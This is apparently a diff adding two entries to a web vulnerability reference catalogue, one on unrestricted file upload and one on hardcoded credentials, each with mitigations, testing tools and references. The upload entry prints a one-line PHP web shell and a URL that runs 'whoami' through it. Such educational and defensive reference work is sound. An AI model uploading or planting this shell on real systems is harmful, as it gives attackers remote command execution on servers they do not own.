@@ -8095,5 +8095,101 @@ If `victim.com` misconfigures CORS, attacker can exfiltrate data cross-origin.
 - https://portswigger.net/web-security/cors
 - https://github.com/chenjj/CORScanner
 ---
+# WEBVULN-081: Unrestricted File Upload
 
+## Category  
+File Handling / Server-Side Vulnerability
 
+## Vulnerability  
+**Unrestricted File Upload**
+
+## Description  
+Unrestricted file upload allows attackers to upload files without proper validation. This can lead to:
+- Remote Code Execution (RCE)
+- Cross-Site Scripting (XSS)
+- Denial of Service (DoS)
+- Phishing via malicious HTML pages
+
+Attackers typically upload scripts like `.php`, `.jsp`, or `.exe` that execute on the server.
+
+## Demo / Proof of Concept
+
+### Scenario:
+Upload endpoint accepts arbitrary files without filtering extensions or MIME types.
+
+### Exploit:
+Upload a PHP shell:
+```php
+<?php system($_GET['cmd']); ?>
+```
+
+Then access:
+```
+https://target.com/uploads/shell.php?cmd=whoami
+```
+
+## Mitigation
+
+- Restrict file types by validating extensions and MIME types.
+- Rename uploaded files to randomized names.
+- Store uploads outside the web root.
+- Use file content scanning libraries or AVs.
+- Set appropriate permissions on upload directories.
+- Use static file servers (e.g., S3) with no execution permissions.
+
+## Testing Tools / Techniques
+
+- Burp Suite Repeater
+- Upload a `.php`, `.asp`, `.jsp`, `.svg` payload
+- `curl -F` or Postman for multipart/form-data testing
+
+## References
+
+- https://owasp.org/www-community/vulnerabilities/Unrestricted_File_Upload
+- https://portswigger.net/web-security/file-upload
+---
+# WEBVULN-082: Use of Hardcoded Credentials
+
+## Category  
+Authentication / Configuration Management
+
+## Vulnerability  
+**Use of Hardcoded Credentials**
+
+## Description  
+Hardcoding credentials (usernames, passwords, API keys) directly in source code, configuration files, or version control introduces a major security risk. If the code is leaked or accessible (e.g., via GitHub), attackers can use the credentials to gain unauthorized access to services or systems.
+
+## Demo / Proof of Concept
+
+### Example (JavaScript in frontend bundle)
+```js
+const API_KEY = "sk_live_ABC123456789";
+```
+
+### Example (config file checked into git)
+```bash
+DB_USER=admin
+DB_PASS=SuperSecret123
+```
+
+## Mitigation
+
+- Never hardcode credentials in source code.
+- Use environment variables or secure credential stores (e.g., HashiCorp Vault, AWS Secrets Manager).
+- Audit repositories for sensitive data with tools like `truffleHog`, `GitLeaks`.
+- Rotate credentials regularly and enforce least privilege.
+- Use CI/CD to inject secrets securely at runtime.
+
+## Testing Tools / Techniques
+
+- Code review (manual and automated)
+- Git history scanning (`git log -S 'password'`)
+- GitHub Secret Scanning alerts
+- `truffleHog`, `gitleaks`, `shhgit`
+
+## References
+
+- https://owasp.org/www-community/vulnerabilities/Use_of_hard-coded_password
+- https://github.com/zricethezav/gitleaks
+- https://trufflesecurity.com/trufflehog
+---
